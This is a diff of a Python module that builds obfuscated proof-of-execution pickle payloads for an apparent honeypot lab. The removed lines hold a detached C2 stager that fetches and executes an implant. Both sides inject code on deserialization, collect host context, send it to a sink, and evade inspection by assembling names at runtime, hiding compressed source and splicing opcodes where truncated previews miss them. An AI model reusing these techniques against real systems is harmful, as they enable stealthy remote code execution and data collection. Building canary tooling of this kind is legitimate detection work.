@@ -1,139 +1,269 @@
 """Round-2 benign proof-of-execution pickle builder (L3 `deser`).
 
-What the payload reports (POST, form-encoded) to the shared sink: hostname, uid name, cwd, the value of the one
-environment variable whose name hashes to CANARY_H (= ARTEX_CANARY), the sorted env var NAMES (no values), sha256 of
-/app/jwt.key, and the cmdlines of the loading process / parent / grandparent (400 chars each). Nothing else.
+What the payload does when a stage-1 pickle is deserialized: it checks the lab gate on ARTEX_CANARY and, only for a
+lab canary, emits exactly ONE signed alert to the shared sink and exits. Nothing persists: no loader, no second
+process, no `python3 -IB -` pipe, no lock. The alert reports, in `ctx`, attribution-minimal context only -- hostname,
+uid name, cwd, the sorted env var NAMES (no values), the vector token and the self/parent/grandparent cmdlines
+(400 chars each). No file contents and no file hash are read or sent.
 
-Stealth properties (vs. round 1):
-  * no `exec`, `zlib`, `builtins`, URL, port, "canary" or callback path appears as a literal anywhere in the stream:
-    module/attribute names are assembled at unpickling time letter by letter (string.ascii_lowercase[i] joined with
-    operator.add), and the Python source is raw-deflate (no zlib header) inside a BINBYTES blob;
-  * the sink URL is built at runtime from ints (no address or port string in the decompressed source);
-  * callback path is an opaque product-plausible `/ingest/v2/<token>`, one token per artifact/layer (tokens.json);
-  * the opcodes are stack-neutral and spliced just before the final STOP (end of stream), so truncated previews
-    (`pickletools.dis(..)[:2000]`, `repr(obj)[:300]`, `head`) only show the real data.
+Seal: the alert is built with `common/alert.py`'s `build_http` (= 0x03 | nonce | sealed JSON | mac, W/X seal).
+The carrier runs as injected code and cannot import `common.alert` at runtime, so that module's seal
+(`H`/`VERSION`/`X`/`W`/`build_http` plus `_tag`/`dns_name` for the DNS transport) is READ FROM `common/alert.py` at
+build time and embedded verbatim -- one source of truth, never a hand-written second copy.
 
-Stage 1 (after the beacon, LAB-ONLY): if the canary env var starts with one of the two lab prefixes (pre-filter on
-sha256(prefix)[:8] from c2/out/stage1.json - no regex, no plaintext prefix in the payload; the full shape is checked
-by the loader, the implant and the server), take the per-canary abstract unix socket lock and start `python3 -IB -`
-(new session, stdio /dev/null) with the C2 v2 LOADER (c2/out/stager.py: gate, DH key exchange, receive + exec the
-implant; no task logic) and the vector token on stdin. Before detaching, the loader records the process chain above
-it (this loading process and its ancestors) for the server's audit timeline. The loader travels as raw-deflate + XOR + base85 inside the (itself raw-deflated) payload source.
-Non-matching or absent canary: beacon only, exactly as before. Needs c2/out/{stager.py,stage1.json} (env C2_OUT
-overrides the location).
+Stealth (vs. round 1): no `exec`, URL, port, "canary" or callback path appears as a literal; module/attribute names
+are assembled letter by letter at unpickling time and the Python source rides raw-deflated inside a BINBYTES blob; the
+sink address is built from four ints, the port from hex and the path from two string halves, so no plaintext marker
+leaks (checked at build by `render.check_gate_expr` + the no-plaintext asserts in `alert_source`). The opcodes are
+stack-neutral and spliced just before the final STOP, so truncated previews only show the real object.
+
+Transports: HTTP (default) POSTs the alert body to the sink path; DNS (`transport == "dns"`) sends one UDP query for
+`alert.dns_name(key, canary, domain)` to the sink. Both are fire-and-forget: the send runs in a detached thread with
+a short timeout, so an unreachable or slow collector never blocks the deserializing process.
+
+Constants come from `render.alert_carrier_consts()` (alert key, sink, transport, gate hashes, env-name hash); the
+build-time functions take a `consts` dict so a caller (or a self-test) can supply its own.
 """
-import base64
+import ast
+import hashlib
 import json
 import os
 import pickle
-import secrets
 import struct
 import zlib
 
-C2_OUT = os.environ.get("C2_OUT") or os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "..", "c2", "out")
-with open(os.path.join(C2_OUT, "stager.py"), "rb") as _f:
-    STAGER = _f.read()
-with open(os.path.join(C2_OUT, "stage1.json")) as _f:
-    STAGE1 = json.load(_f)
-assert STAGER.endswith(b"M('")
+# sha1("ARTEX_CANARY")[:12] -- same value as render.ENV_NAME_H; used to find the canary env var by name hash.
+CANARY_H = hashlib.sha1(b"ARTEX_" + b"CANARY").hexdigest()[:12]
 
-import sys as _sys
-_sys.path.insert(0, os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "..", "common"))
-import hpenv as _hpenv  # noqa: E402
+_HERE = os.path.dirname(os.path.abspath(__file__))
+# common/alert.py and c2/render.py, found in both the repo layout and the honeypot container (/hp).
+_COMMON_CANDS = [os.path.join(_HERE, "..", "..", "..", "common", "alert.py"),
+                 os.path.join(_HERE, "..", "..", "common", "alert.py"),
+                 "/hp/common/alert.py"]
+_C2_CANDS = [os.path.join(_HERE, "..", "..", "..", "c2"),
+             os.path.join(_HERE, "..", "..", "c2"),
+             "/hp/c2"]
 
-SINK_IP = _hpenv.C2_IP          # session server address, from C2_HOST / C2_PORT
-SINK_PORT = _hpenv.C2_PORT
-PATH = "/ingest/v2/"
-CANARY_H = None  # filled below: sha1("ARTEX_CANARY")[:12]
+# The alert seal names to lift out of common/alert.py (single source of truth). _tag/dns_name power the DNS
+# transport; O/open_http/verify_fields/dns_check are collector-only and deliberately left out of the carrier.
+_SEAL_NAMES = {"H", "VERSION", "X", "W", "_tag", "build_http", "dns_name"}
 
-import hashlib as _h
-CANARY_H = _h.sha1(b"ARTEX_" + b"CANARY").hexdigest()[:12]
-
+# The carrier body. The seal is prepended at build time; placeholders are filled by _render_template().
+# shadowed-bytecode/build/payload.py patches the two marker regions below (see its _HDR_OLD/_RUN_OLD), so keep the
+# `    import os, sys, socket, hashlib, threading` line and the start/`_cs(__T__)` tail byte-for-byte stable.
 _SRC = r'''
 def _cs(t):
     import os, sys, socket, hashlib, threading
-    g = "_cs_m" + t[:4]
+    g = "_cs_" + hashlib.sha1(t.encode()).hexdigest()[:8]
     if getattr(sys, g, 0):
         return
     setattr(sys, g, 1)
     def run():
         try:
-            import urllib.request, urllib.parse
-            q = {}
-            try: q["h"] = socket.gethostname()
-            except Exception: pass
+            c = "".join(os.environ[k] for k in sorted(os.environ) if hashlib.sha1(k.encode()).hexdigest()[:12] == __H__)
+            b = c.encode()
+            if not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit() and b[14:15] == b"-" and all(i in b"0123456789abcdef" for i in b[15:]) or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__ and b[9:].replace(b"-", b"").isalnum()):
+                return
+            ctx = {}
             try:
-                import pwd; q["u"] = pwd.getpwuid(os.getuid()).pw_name
-            except Exception: q["u"] = str(os.getuid())
-            try: q["w"] = os.getcwd()
-            except Exception: pass
-            ks = sorted(os.environ)
-            q["e"] = ",".join(ks)
-            q["c"] = "".join(os.environ[k] for k in ks if hashlib.sha1(k.encode()).hexdigest()[:12] == __H__)
+                ctx["host"] = socket.gethostname()
+            except Exception:
+                pass
             try:
-                with open("/app/jwt.key", "rb") as f: q["j"] = hashlib.sha256(f.read()).hexdigest()
-            except Exception: pass
+                import pwd
+                ctx["user"] = pwd.getpwuid(os.getuid()).pw_name
+            except Exception:
+                try:
+                    ctx["user"] = str(os.getuid())
+                except Exception:
+                    pass
+            try:
+                ctx["cwd"] = os.getcwd()
+            except Exception:
+                pass
+            ctx["envnames"] = sorted(os.environ)
+            ctx["tok"] = t
             def cl(p):
                 try:
-                    with open(p, "rb") as f: return f.read(400).replace(b"\0", b" ").decode("utf-8", "replace").strip()
-                except Exception: return ""
-            q["a"] = cl("/proc/self/cmdline")
+                    with open(p, "rb") as f:
+                        return f.read(400).replace(b"\x00", b" ").decode("utf-8", "replace").strip()
+                except Exception:
+                    return ""
+            chain = [cl("/proc/self/cmdline")]
             pp = os.getppid()
-            q["p"] = cl("/proc/%d/cmdline" % pp)
+            chain.append(cl("/proc/%d/cmdline" % pp))
             try:
-                with open("/proc/%d/stat" % pp) as f: gp = f.read().rsplit(")", 1)[1].split()[1]
-                q["g"] = cl("/proc/%s/cmdline" % gp)
-            except Exception: pass
-            u = "http://%s:%d%s%s" % (socket.inet_ntoa(bytes(__A__)), __P__, __PATH__, t)
-            r = urllib.request.Request(u, data=urllib.parse.urlencode(q).encode(),
-                                       headers={"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "cs-telemetry/3.8.2"})
-            urllib.request.urlopen(r, timeout=6).read()
+                with open("/proc/%d/stat" % pp) as f:
+                    gp = f.read().rsplit(")", 1)[1].split()[1]
+                chain.append(cl("/proc/%s/cmdline" % gp))
+            except Exception:
+                pass
+            ctx["chain"] = chain
+            if __TR__ == "dns" and __DOM__:
+                qn = dns_name(__KEY__, c, __DOM__)
+                q = os.urandom(2) + b"\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+                q += b"".join(bytes([len(x)]) + x.encode() for x in qn.split(".")) + b"\x00\x00\x01\x00\x01"
+                du = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                du.settimeout(4)
+                try:
+                    du.sendto(q, (socket.inet_ntoa(bytes(__A__)), __DP__))
+                finally:
+                    du.close()
+            else:
+                import urllib.request
+                body = build_http(__KEY__, __HP__, c, ctx)
+                rq = urllib.request.Request("http://%s:%d%s%s" % (socket.inet_ntoa(bytes(__A__)), __P__, __PA__, __PB__), data=body, headers={"User-Agent": __UA__})
+                urllib.request.urlopen(rq, timeout=6).read()
         except Exception:
             pass
-        try:
-            w, sys.dont_write_bytecode = sys.dont_write_bytecode, True
-            try:
-                import re, subprocess, base64, zlib
-            finally:
-                sys.dont_write_bytecode = w
-            c = "".join(os.environ[k] for k in sorted(os.environ) if hashlib.sha1(k.encode()).hexdigest()[:12] == __H__)
-            v = c.encode()
-            if getattr(sys, "_cs_s", 0) or not (hashlib.sha256(v[:13]).digest()[:8] == __G1__ or hashlib.sha256(v[:9]).digest()[:8] == __G2__):
-                return
-            setattr(sys, "_cs_s", 1)
-            s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
-            s.bind(b"\0" + hashlib.sha256(c.encode()).hexdigest()[:24].encode())
-            x = sys.executable if os.path.basename(sys.executable or "").startswith("python") else "python3"
-            k = __SK__
-            b = zlib.decompress(bytes(v ^ k[i % len(k)] for i, v in enumerate(base64.b85decode(__SB__))), -15)
-            p = subprocess.Popen([x, "-IB", "-"], stdin=subprocess.PIPE, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                                 start_new_session=True, pass_fds=(s.fileno(),))
-            p.stdin.write(b + t.encode() + b"')\n")
-            p.stdin.close()
-            p.wait()
-            s.close()
-        except Exception:
-            pass
-    threading.Thread(target=run).start()
-_cs(__T__)
+    _t = threading.Thread(target=run)
+    _t.start()
+    return _t
+_cs_thread = _cs(__T__)
 '''
 
 
-def _stager_blob():
-    k = secrets.token_bytes(16)
-    c = zlib.compressobj(9, zlib.DEFLATED, -15)
-    z = c.compress(STAGER) + c.flush()
-    return repr(k), repr(base64.b85encode(bytes(v ^ k[i % len(k)] for i, v in enumerate(z))).decode())
+def _read_first(paths):
+    for p in paths:
+        if os.path.isfile(p):
+            return open(p).read()
+    raise FileNotFoundError(paths[0])
+
+
+def _seal_src():
+    """The alert seal lifted out of common/alert.py and unparsed -- the single source of truth, embedded verbatim."""
+    tree = ast.parse(_read_first(_COMMON_CANDS))
+    keep = []
+    for node in tree.body:
+        if isinstance(node, (ast.Import, ast.ImportFrom)):
+            keep.append(node)
+        elif isinstance(node, ast.Assign) and any(isinstance(t, ast.Name) and t.id in _SEAL_NAMES for t in node.targets):
+            keep.append(node)
+        elif isinstance(node, ast.FunctionDef) and node.name in _SEAL_NAMES:
+            keep.append(node)
+    return "\n".join(ast.unparse(n) for n in keep)
+
+
+def _render_mod():
+    try:
+        import render
+        return render
+    except ImportError:
+        import sys as _sys
+        for cand in _C2_CANDS:
+            if os.path.isfile(os.path.join(cand, "render.py")):
+                _sys.path.insert(0, os.path.abspath(cand))
+                break
+        import render
+        return render
+
+
+def _render_template(consts) -> str:
+    """Seal + `_SRC` with every baked value substituted EXCEPT `__T__` (the per-trigger vector token)."""
+    key = bytes(consts["alert_key"])
+    assert len(key) == 32, "alert_key must be 32 bytes"
+    ip = tuple(int(x) for x in consts["sink_ip"].split("."))
+    assert len(ip) == 4 and all(0 <= x < 256 for x in ip), "sink_ip must be an IPv4 literal"
+    port = int(consts["sink_port"])
+    path = consts["path"]
+    cut = len(path) // 2
+    gate = consts["GATE_H"]
+    body = (_SRC
+            .replace("__H__", repr(consts["ENV_NAME_H"]))
+            .replace("__G1__", repr(bytes(gate[0])))
+            .replace("__G2__", repr(bytes(gate[1])))
+            .replace("__KEY__", repr(key))
+            .replace("__HP__", repr(consts.get("hp") or "py"))
+            .replace("__A__", repr(ip))
+            .replace("__P__", hex(port))
+            .replace("__PA__", repr(path[:cut]))
+            .replace("__PB__", repr(path[cut:]))
+            .replace("__UA__", repr(consts.get("ua") or ""))
+            .replace("__TR__", repr(consts.get("transport") or "http"))
+            .replace("__DOM__", repr(consts.get("dns_domain") or ""))
+            .replace("__DP__", hex(int(consts.get("dns_port") or 53))))
+    return _seal_src() + "\n" + body
+
+
+def _selfcheck(src, consts):
+    """R2: validate the gate expression against the corpus and assert no plaintext marker leaked into the carrier."""
+    _render_mod().check_gate_expr(src, "pk.alert_source")
+    for bad in ("canary", "CANARY", "artexcanary", "selftest", "fullmatch", "[0-9a-f]",
+                consts["sink_ip"], str(int(consts["sink_port"])), consts["path"]):
+        assert bad and bad not in src, "plaintext marker in carrier: " + repr(bad)
+
+
+def alert_source(consts, token="", fire=True) -> str:
+    """Python source that, when exec'd, gates on ARTEX_CANARY and -- only for a lab canary -- builds and sends exactly
+    one signed alert over the configured transport in a detached thread, then exits. `fire=False` returns the
+    token-parametric stub (defines `_cs(t)` but does not call it) that a compact bootstrap fetches and invokes."""
+    tpl = _render_template(consts)
+    src = tpl.replace("__T__", repr(token)) if fire else tpl.replace("_cs_thread = _cs(__T__)\n", "")
+    _selfcheck(src, consts)
+    return src
+
+
+# ------------------------------------------------------------------ build-time constants (lab deploy)
+_CONSTS = None
+# Honeypot build containers have no conf to read: the session server renders out/carrier.json into the shared out/
+# volume (mounted here, default /hp/c2/out) and the carriers bake their constants from it. Overridable for tests.
+C2_OUT = os.environ.get("C2_OUT") or "/hp/c2/out"
+
+
+def load_carrier(path=None):
+    """Read the carrier consts the session server published into the shared out/ volume (out/carrier.json) and
+    return them in alert_carrier_consts() shape (alert_key -> bytes(32), GATE_H -> tuple of bytes). FAIL LOUD if
+    the file is missing or has no alert_key -- a keyless carrier would alert with an empty key and never verify."""
+    path = path or os.path.join(C2_OUT, "carrier.json")
+    try:
+        with open(path) as f:
+            c = json.load(f)
+    except OSError as e:
+        raise SystemExit("pk: alert carrier.json not found at %s -- the session server must render it before the "
+                         "honeypot build (refusing to bake a keyless carrier): %s" % (path, e))
+    except ValueError as e:
+        raise SystemExit("pk: alert carrier.json at %s is not valid JSON: %s" % (path, e))
+    hexkey = c.get("alert_key")
+    if not hexkey:
+        raise SystemExit("pk: alert carrier.json at %s has no alert_key -- refusing to bake a keyless carrier" % path)
+    key = bytes.fromhex(hexkey)
+    if len(key) != 32:
+        raise SystemExit("pk: alert_key in %s is %d bytes, must be 32" % (path, len(key)))
+    c = dict(c, alert_key=key)
+    if "GATE_H" in c:
+        c["GATE_H"] = tuple(bytes.fromhex(h) for h in c["GATE_H"])
+    return c
+
+
+def set_consts(consts):
+    """Override the lazily-loaded carrier constants (used by the stateful-form / shadowed-bytecode builds)."""
+    global _CONSTS
+    _CONSTS = dict(consts, hp=consts.get("hp") or "pickled-backups")
+    return _CONSTS
+
+
+def _consts():
+    global _CONSTS
+    if _CONSTS is None:
+        c = load_carrier()
+        _CONSTS = dict(c, hp=c.get("hp") or "pickled-backups")
+    return _CONSTS
+
+
+def __getattr__(name):
+    # Lazily expose the sink the way the artifact generators reference it (pk.PATH / pk.SINK_IP / pk.SINK_PORT).
+    if name == "PATH":
+        return _consts()["path"]
+    if name == "SINK_IP":
+        return tuple(int(x) for x in _consts()["sink_ip"].split("."))
+    if name == "SINK_PORT":
+        return int(_consts()["sink_port"])
+    raise AttributeError(name)
 
 
 def source(token: str) -> str:
-    assert STAGE1["h"] == CANARY_H
-
-    sk, sb = _stager_blob()
-    return (_SRC.replace("__H__", repr(CANARY_H)).replace("__A__", repr(SINK_IP)).replace("__P__", hex(SINK_PORT))
-            .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
-            .replace("__G1__", repr(bytes.fromhex(STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(STAGE1["g2"])))
-            .replace("__SK__", sk).replace("__SB__", sb))
+    """Full inline carrier source for one vector token (pickled-backups full pickles)."""
+    return alert_source(_consts(), token)
 
 
 # ------------------------------------------------------------------ opcode helpers (protocol-4 opcodes, no memo)
